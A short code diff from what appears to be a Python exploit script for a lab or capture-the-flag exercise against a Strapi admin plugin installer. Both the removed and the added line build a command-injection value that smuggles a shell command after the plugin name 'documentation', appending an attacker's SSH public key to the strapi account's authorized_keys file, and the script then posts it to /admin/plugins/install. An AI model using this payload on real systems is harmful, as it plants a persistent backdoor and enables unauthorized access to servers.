@@ -95,7 +95,7 @@ def main() -> None:
         # The vulnerable plugin installer concatenates the supplied plugin
         # value into a shell command. Append only this disposable player's
         # public key to the real strapi account authorized_keys file.
-        plugin = "documentation && echo " + public_key + " >> /opt/strapi/.ssh/authorized_keys"
+        plugin = "documentation && $(echo '" + public_key + "' >> /opt/strapi/.ssh/authorized_keys)"
         try:
             session.post(
                 HTTP + "/admin/plugins/install",
